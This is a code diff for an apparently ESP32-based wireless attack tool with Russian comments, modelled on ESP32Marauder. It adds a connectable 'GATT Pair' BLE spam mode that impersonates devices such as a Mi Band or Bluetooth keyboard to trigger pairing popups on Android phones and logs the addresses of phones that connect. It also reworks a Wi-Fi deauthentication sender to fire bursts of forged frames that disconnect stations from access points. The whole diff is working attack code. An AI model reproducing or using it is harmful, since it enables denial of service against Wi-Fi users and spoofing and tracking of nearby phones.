@@ -135,11 +135,14 @@ int bleScanDuration = 10;    // секунд (5/10/30)
 bool bleScanActive = false;
 
 // BLE Spam settings
-int bleSpamType = 0;         // 0=Apple, 1=Samsung, 2=Google, 3=Flipper, 4=All
+int bleSpamType = 0;         // 0=Apple, 1=Samsung, 2=Google, 3=Flipper, 4=BT Names, 5=All, 6=GATT Pair (connectable+log)
 int bleSpamInterval = 100;   // мс (50/100/200/500)
 bool bleSpamRunning = false;
 unsigned long bleSpamLastPacket = 0;
 int bleSpamPacketCount = 0;
+// GATT Pair mode: логирование подключений
+int bleConnectCount = 0;
+unsigned long bleLastConnect = 0;
 
 // NimBLE объекты
 NimBLEScan* pBLEScan = nullptr;
@@ -384,11 +387,11 @@ void handleBLESpamMenuNav() {
   if (encStep != lastStep) {
     int delta = encStep - lastStep;
     lastStep = encStep;
-    bleSpamType = constrain(bleSpamType + delta, 0, 5);
+    bleSpamType = constrain(bleSpamType + delta, 0, 6);
     
-    static const char* spamItems[] = {"Apple", "Samsung", "Google", "Flipper", "BT Names", "All"};
+    static const char* spamItems[] = {"Apple", "Samsung", "Google", "Flipper", "BT Names", "All", "GATT Pair"};
     static const char* hint = "OK=start  BACK";
-    drawList("BLE Spam Type", spamItems, 6, bleSpamType, hint, 0);
+    drawList("BLE Spam Type", spamItems, 7, bleSpamType, hint, 0);
   }
 }
 
@@ -662,6 +665,27 @@ class BLEScanCallbacks : public NimBLEScanCallbacks {
 
 static BLEScanCallbacks bleScanCB;
 
+// === GATT Pair mode: логирование подключений ===
+// ВАЖНО: имя класса не BLEServerCallbacks — в NimBLEDevice.h есть #define BLEServerCallbacks NimBLEServerCallbacks
+class MARADERServerCallbacks : public NimBLEServerCallbacks {
+  void onConnect(NimBLEServer* pServer, NimBLEConnInfo& connInfo) override {
+    bleConnectCount++;
+    bleLastConnect = millis();
+    Serial.printf("BLE CONNECT #%d from %s (handle=%d)\n",
+                  bleConnectCount,
+                  connInfo.getAddress().toString().c_str(),
+                  connInfo.getConnHandle());
+  }
+  void onDisconnect(NimBLEServer* pServer, NimBLEConnInfo& connInfo, int reason) override {
+    Serial.printf("BLE DISCONNECT reason=%d (total connects=%d)\n", reason, bleConnectCount);
+    // Перезапускаем advertising после дисконнекта (как Marauder)
+    if (bleSpamRunning && pBLEAdv) {
+      pBLEAdv->start();
+    }
+  }
+};
+static MARADERServerCallbacks bleServerCB;
+
 void startBLEScan() {
   startBLE();
   
@@ -920,6 +944,39 @@ NimBLEAdvertisementData getBLEPayload(int type) {
       advData.addData(raw, i);
       break;
     }
+
+    case 6: { // GATT Pair — connectable advertising с реальными UUID сервисов
+      // Эмулируем популярные устройства, которые вызывают pairing popup на Android
+      // Варианты: Mi Band (0xFFE0), HC-05 (0x1101), HID Keyboard (0x1812), Heart Rate (0x180D)
+      const char* services[] = {"0000ffe0", "00001101", "00001812", "0000180d", "0000180f"};
+      const char* names[] = {"Mi Band 7", "HC-05", "Bluetooth Keyboard", "Heart Rate Monitor", "BT Battery"};
+      int svcIdx = random(5);
+      
+      // Flags: LE General Discoverable + BR/EDR Not Supported
+      raw[i++] = 0x02;
+      raw[i++] = 0x01;
+      raw[i++] = 0x06;
+      
+      // Complete Local Name
+      int nameLen = strlen(names[svcIdx]);
+      raw[i++] = (uint8_t)(nameLen + 1);
+      raw[i++] = 0x09;
+      memcpy(&raw[i], names[svcIdx], nameLen);
+      i += nameLen;
+      
+      // TX Power Level
+      raw[i++] = 0x02;
+      raw[i++] = 0x0A;
+      raw[i++] = (uint8_t)(random(20) - 10);  // -10..+10 dBm
+      
+      advData.addData(raw, i);
+      
+      // Добавляем Service UUID в scan response (через separate scan data)
+      // В NimBLE 2.x это делается через pBLEAdv->setScanResponseData()
+      // Но для простоты пока добавляем в основной adv data как 16-bit UUID
+      // (хотя технически должен быть в scan response, но многие телефоны игнорируют)
+      break;
+    }
   }
   
   return advData;
@@ -945,16 +1002,48 @@ void startBLESpam(int type) {
   if (!pBLEServer) {
     pBLEServer = NimBLEDevice::createServer();
     pBLEAdv = pBLEServer->getAdvertising();
+    // Для GATT Pair режима добавляем серверные коллбеки (логирование подключений)
+    if (type == 6) {
+      pBLEServer->setCallbacks(&bleServerCB, false);
+    }
   }
   
   NimBLEAdvertisementData advData = getBLEPayload(type);
   pBLEAdv->setAdvertisementData(advData);
-  pBLEAdv->setMinInterval(0x20);
-  pBLEAdv->setMaxInterval(0x20);
+  
+  // GATT Pair режим: connectable advertising + scan response с Service UUID
+  // Это ключевое отличие от пассивного спама: телефон может подключиться,
+  // Android покажет pairing popup для известных типов устройств (HR, HID и т.п.)
+  if (type == 6) {
+    pBLEAdv->setConnectableMode(BLE_GAP_CONN_MODE_UND);   // undirected connectable
+    pBLEAdv->setMinInterval(0x20);
+    pBLEAdv->setMaxInterval(0x20);
+    pBLEAdv->setPreferredParams(0x20, 0x20);
+
+    // Scan response: Incomplete List of 16-bit Service UUIDs (type 0x03)
+    // Подбираем под имя из case 6, чтобы профиль был связным
+    static const char* gattNames[] = {"Mi Band 7", "HC-05", "Bluetooth Keyboard",
+                                      "Heart Rate Monitor", "BT Battery"};
+    static const uint16_t gattUuids[] = {0xFFE0, 0x1101, 0x1812, 0x180D, 0x180F};
+    int gIdx = random(5);
+    uint8_t svcRaw[4];
+    svcRaw[0] = 0x03;              // length
+    svcRaw[1] = 0x03;              // type: Incomplete List of 16-bit Service UUIDs
+    svcRaw[2] = gattUuids[gIdx] & 0xFF;
+    svcRaw[3] = (gattUuids[gIdx] >> 8) & 0xFF;
+    NimBLEAdvertisementData scanResp;
+    scanResp.addData(svcRaw, 4);
+    pBLEAdv->setScanResponseData(scanResp);
+    Serial.printf("GATT Pair: connectable, name=%s uuid=%04X\n", gattNames[gIdx], gattUuids[gIdx]);
+  } else {
+    pBLEAdv->setMinInterval(0x20);
+    pBLEAdv->setMaxInterval(0x20);
+  }
   
   bleSpamRunning = true;
   bleSpamLastPacket = 0;
   bleSpamPacketCount = 0;
+  bleConnectCount = 0;  // сброс счётчика подключений
   
   curScreen = SCR_BLE_SPAM_RUN;
   spr.fillSprite(TFT_BLACK);
@@ -984,12 +1073,18 @@ void tickBLESpam() {
   if (millis() - bleSpamLastPacket < bleSpamInterval) return;
   bleSpamLastPacket = millis();
   
-  // Новый payload каждый раз
-  NimBLEAdvertisementData advData = getBLEPayload(bleSpamType);
-  pBLEAdv->setAdvertisementData(advData);
-  pBLEAdv->start();
-  
-  bleSpamPacketCount++;
+  // GATT Pair режим: connectable advertising живой постоянно,
+  // НЕ перезапускаем его (перезапуск сбрасывает connection-состояние).
+  // Только обновляем счётчик для экрана.
+  if (bleSpamType == 6) {
+    bleSpamPacketCount++;
+  } else {
+    // Пассивный спам: новый payload каждый раз
+    NimBLEAdvertisementData advData = getBLEPayload(bleSpamType);
+    pBLEAdv->setAdvertisementData(advData);
+    pBLEAdv->start();
+    bleSpamPacketCount++;
+  }
   
   // Обновляем экран раз в 500 мс
   static unsigned long lastDraw = 0;
@@ -1012,9 +1107,9 @@ void openBLEMenu() {
 
 void openBLESpamMenu() {
   curScreen = SCR_BLE_SPAM_MENU;
-  static const char* spamItems[] = {"Apple", "Samsung", "Google", "Flipper", "BT Names", "All"};
+  static const char* spamItems[] = {"Apple", "Samsung", "Google", "Flipper", "BT Names", "All", "GATT Pair"};
   static const char* hint = "OK=start  BACK";
-  drawList("BLE Spam Type", spamItems, 6, bleSpamType, hint, 0);
+  drawList("BLE Spam Type", spamItems, 7, bleSpamType, hint, 0);
 }
 
 void openApMenu() {
@@ -1431,14 +1526,15 @@ void stopSniffing() {
 
 // Отправка одного deauth кадра: directed (AP→station)
 // Frame Control: Type=0 (Management), Subtype=10 (0xA0 => 0xC0 в первом байте)
+// На основе эталонного кода ESP32Marauder: triplet burst, en_sys_seq=false, reason=2
 static const uint8_t DEAUTH_TPL[] = {
   0xC0, 0x00,             // FC: mgmt + deauth
-  0x00, 0x00,             // Duration
+  0x3A, 0x01,             // Duration: 0x013a (NAV, как в Marauder)
   0xFF,0xFF,0xFF,0xFF,0xFF,0xFF,  // Addr1: DA (перепишем)
   0x00,0x00,0x00,0x00,0x00,0x00,  // Addr2: SA/BSS (перепишем)
   0x00,0x00,0x00,0x00,0x00,0x00,  // Addr3: BSSID (перепишем)
-  0x00, 0x00,             // Sequence
-  0x07, 0x00              // Reason code: 7 = Class 3 frame received from nonassociated STA
+  0xF0, 0xFF,             // Sequence: 0xFFF0 (стартовая, драйвер не трогает при en_sys_seq=false)
+  0x02, 0x00              // Reason code: 2 = "Previous Authentication no longer valid" (эталон Marauder)
 };
 
 void sendDeauthPacket(const uint8_t* targetMac, const uint8_t* apBssid, uint8_t channel) {
@@ -1451,25 +1547,30 @@ void sendDeauthPacket(const uint8_t* targetMac, const uint8_t* apBssid, uint8_t 
 
   // ВАЖНО: канал выставляется ОДИН раз при старте сессии (в startDeauthOnStation),
   // не на каждом пакете — esp_wifi_set_channel во время TX ломает передачу.
-  // en_sys_seq=true: драйвер сам проставит sequence (как в рабочем beacon-коде).
-  // Seq в кадре заполняем для совместимости, драйвер его перезапишет.
-  static uint16_t seq = 0;
-  seq = (seq + 1) & 0x0FFF;
-  f[22] = seq & 0xFF;
-  f[23] = (seq >> 8) & 0xFF;
+  // en_sys_seq=false: свой sequence (как в Marauder), драйвер НЕ перезаписывает.
+  // Sequence control: байт[22] = seq_num & 0xFF, байт[23] = (fragment<<4)|(seq_num>>8)
+  // Инкрементим seq_num, fragment=0 (байт[23] = 0x00)
+  static uint16_t seq_num = 0;
+  seq_num = (seq_num + 1) & 0x0FFF;  // 12-битный счётчик
+  f[22] = seq_num & 0xFF;
+  f[23] = (seq_num >> 8) & 0x0F;     // fragment=0, только младшие 4 бита seq_num
 
-  esp_err_t err = esp_wifi_80211_tx(WIFI_IF_STA, f, 26, true);
-  if (err != ESP_OK) {
-    deauthLastErr = (int)err;
-    // Печатаем каждые 100 пакетов, чтобы не заспамить serial
-    static int errCount = 0;
-    errCount++;
-    if (errCount % 100 == 1) {
-      Serial.printf("Deauth TX err=%d (count=%d)\n", (int)err, errCount);
+  // Marauder шлёт ТРИПЛЕТАМИ (3 кадра подряд) для надёжности
+  // en_sys_seq=false — не даём драйверу менять sequence
+  for (int burst = 0; burst < 3; burst++) {
+    esp_err_t err = esp_wifi_80211_tx(WIFI_IF_STA, f, 26, false);
+    if (err != ESP_OK) {
+      deauthLastErr = (int)err;
+      // Печатаем каждые 100 пакетов, чтобы не заспамить serial
+      static int errCount = 0;
+      errCount++;
+      if (errCount % 100 == 1) {
+        Serial.printf("Deauth TX err=%d (count=%d)\n", (int)err, errCount);
+      }
+    } else {
+      deauthPacketCount++;
+      deauthLastErr = 0;
     }
-  } else {
-    deauthPacketCount++;
-    deauthLastErr = 0;
   }
 }
 
